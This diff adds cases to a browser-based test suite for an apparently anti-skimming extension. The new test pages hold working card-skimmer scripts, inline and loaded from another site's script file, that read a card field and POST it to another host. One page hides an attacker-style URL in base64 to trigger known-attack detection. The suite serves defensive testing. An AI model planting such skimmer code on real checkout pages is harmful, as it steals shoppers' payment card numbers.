@@ -55,6 +55,11 @@ const IBAN = "NL91 ABNA 0417 1643 00";              // 5.1.3: a valid (MOD-97) e
 // 5.1.3: a Dean Edwards packer bootstrap — the shape blockObfuscatedEval stops (security/sec-no-obfuscated-code.js)
 const PACKED = "eval(function(p,a,c,k,e,d){return p}('x',0,0,''.split('|'),0,{}))";
 const EDITED_FIELD = "price";
+const READER_SCRIPT = "/reader.js";
+const HIDDEN_ATTACK_URL = "https://1688360.cc/track.js";   // next version: a known attacker's address, hidden with atob()
+const DEEP_CHECK_WAIT_MS = LATE_SCRIPT_DELAY_MS + 6000;    // late script → Suspicious → load + settle → search                 // next version: another site's script that reads the card field
+const JS_TYPE = "text/javascript";                  // served for paths ending in JS_SUFFIX (else text/html)
+const JS_SUFFIX = ".js";
 // What chrome.action.getBadgeText returns while Chrome shows its own block count (displayActionCountAsBadgeText).
 const CHROME_COUNT_RE = /ActionCount/;
 // 5.1.3 (issue 4): the hidden-field trigger pages — path → expected: true = hidden as a trick (arms), false = layout.
@@ -76,7 +81,7 @@ function sleep(ms) { return new Promise((r) => setTimeout(r, ms)); }
 const ext = arg("extension");
 if (!ext || !existsSync(join(ext, "manifest.json"))) didNotRun("missing or invalid --extension <folder>");
 const EXT = resolve(ext);
-let chromium, C, M, P, R, B, PS;
+let chromium, C, M, P, R, B, PS, AC;
 try { ({ chromium } = await import("playwright")); } catch { didNotRun("the playwright package is not installed"); }
 try {
   C = await import(pathToFileURL(join(EXT, "data/constants.js")).href);
@@ -85,6 +90,7 @@ try {
   R = await import(pathToFileURL(join(EXT, "data/tamper-rules.js")).href);
   B = await import(pathToFileURL(join(EXT, "data/builtin-domains.js")).href);
   PS = await import(pathToFileURL(join(EXT, "data/page-scam-reasons.js")).href);
+  AC = await import(pathToFileURL(join(EXT, "data/allow-categories.js")).href);   // next version: the allow-list word
 } catch (e) { didNotRun(`cannot import extension modules: ${e.message}`); }
 const T = R.TAMPER_RULE;
 const PAY_HOST = B.BUILTIN_PAYMENT.find((h) => h.split(".").length === 2) || B.BUILTIN_PAYMENT[0];   // a payment provider
@@ -163,13 +169,24 @@ function buildPages(port) {
     "/login/reset-token": hiddenPage(`<input name="user"><input type="hidden" name="reset_password_token" value="abc">`),
     "/skim": `<!doctype html><title>pay</title>${CARD_FORM}
       <script>document.getElementById("pay").onclick = () => fetch(${JSON.stringify(other("/c"))},
-        { method: "POST", mode: "no-cors", body: "n=" + encodeURIComponent(document.getElementById("cc").value) }).catch(() => {});</script>`
+        { method: "POST", mode: "no-cors", body: "n=" + encodeURIComponent(document.getElementById("cc").value) }).catch(() => {});</script>`,
+    // Next version (deep check item 2): the skimmer is a script FILE of another site that reads the card field itself.
+    "/skim-reader": `<!doctype html><title>pay</title>${CARD_FORM}<script src="${other(READER_SCRIPT)}"></script>`,
+    // Next version (deep check item 1): a checkout page that turns Suspicious (a late unknown script next to the card
+    // field) and carries signs of a known attack — two window globals, or an attacker's script address
+    // hidden in base64. Nothing is loaded from the attacker's host.
+    "/checkout/attack-signs": `<!doctype html><title>pay</title>${CARD_FORM}
+      <script>window._k7 = 1; window._qxc = [];${lateScript(port)}</script>`,
+    "/checkout/attack-hidden": `<!doctype html><title>pay</title>${CARD_FORM}
+      <script>window.cfg = { u: atob(${JSON.stringify(Buffer.from(HIDDEN_ATTACK_URL).toString("base64"))}) };${lateScript(port)}</script>`,
+    [READER_SCRIPT]: `document.getElementById("pay").onclick = () => fetch(${JSON.stringify(other("/r"))},
+        { method: "POST", mode: "no-cors", body: "n=" + encodeURIComponent(document.getElementById("cc").value) }).catch(() => {});`
   });
 }
 let PAGES = {};
 const server = createServer((req, res) => {
   const path = req.url.split(/[?#]/)[0];
-  res.writeHead(200, { "content-type": "text/html" });
+  res.writeHead(200, { "content-type": path.endsWith(JS_SUFFIX) ? JS_TYPE : "text/html" });
   res.end(PAGES[path] || "<!doctype html><title>other</title><p>" + path);
 });
 await new Promise((r) => server.listen(0, LOCAL_ADDRESS, r));
@@ -335,6 +352,42 @@ try {
     await click(w, "btnIgnore");
   }
   await pg.close();
+
+  // ── next version (deep check item 2): another site's script reads the card field, then sends it ──
+  // Level 2 blocks an unknown third-party script: the shop's firewall is switched off for this case only.
+  const firewallLine = `${AC.ALLOW_CATEGORY_LABEL[AC.ALLOW_CATEGORY.FIREWALL]}: ${HOST_A}`;
+  const listBefore = await allowText();
+  await send({ type: M.MSG_SET_ALLOW_LIST, text: [listBefore, firewallLine].filter(Boolean).join("\n") });
+  await sleep(APPLY_SETTLE_MS);
+  pg = await open(HOST_A, "/skim-reader");
+  await sleep(ARM_SETTLE_MS);
+  await pg.fill("#cc", CARD);
+  warnP = nextWarning();
+  await pg.click("#pay");
+  w = await warnP;
+  if (w) await sleep(ARM_SETTLE_MS);                // the window lists findings that arrive while it opens
+  const readerList = w ? await signalsOf(w) : "";
+  ok("next version: the warning names the script host that read the card field (tgFieldReader)",
+     readerList.includes(ruleLabel(T.CARD_SENT)) && readerList.includes(ruleLabel(T.FIELD_READER)), readerList);
+  ok("…and the page still got the card number (the getter returns what it read)", await pg.evaluate(() => document.getElementById("cc").value) === CARD);
+  if (w) await click(w, "btnIgnore");
+  await pg.close();
+  await send({ type: M.MSG_SET_ALLOW_LIST, text: listBefore });
+  await sleep(APPLY_SETTLE_MS);
+
+  // ── next version (deep check item 1): known-attack signs on a page that is already Suspicious ──
+  for (const [path, what] of [["/checkout/attack-signs", "two window globals"],
+                              ["/checkout/attack-hidden", "an attacker's address hidden in base64"]]) {
+    warnP = nextWarning(DEEP_CHECK_WAIT_MS);
+    pg = await open(HOST_A, path);
+    w = await warnP;
+    if (w) await sleep(ARM_SETTLE_MS);
+    const list = w ? await signalsOf(w) : "";
+    ok(`next version: deep check finds ${what} — "${ruleLabel(T.KNOWN_ATTACK)}", naming OPTIMJACK`,
+       list.includes(ruleLabel(T.KNOWN_ATTACK)) && list.includes("OPTIMJACK"), list);
+    if (w) await click(w, "btnIgnore");
+    await pg.close();
+  }
 
   // ── 5.1.3: an IBAN sent to another site ──
   pg = await open(HOST_A, "/iban");
